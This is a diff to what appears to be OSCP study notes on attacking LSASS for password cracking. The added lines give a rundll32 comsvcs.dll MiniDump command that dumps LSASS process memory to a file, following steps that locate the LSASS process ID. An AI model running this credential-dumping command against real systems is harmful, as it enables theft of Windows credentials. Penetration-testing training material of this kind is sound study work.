@@ -36,4 +36,9 @@ permalink: oscp/techniques/password-cracking/attacking-lsass
 tasklist /svc
 ```
 - `Get-Process lsass` can be used in Powershell
+
 #### 2) Create a dump file using Powershell
+```powershell
+rundll32 C:\windows\system32\comsvcs.dll, MiniDump <PID OF LSASS> C:\lsass.dmp full
+```
+
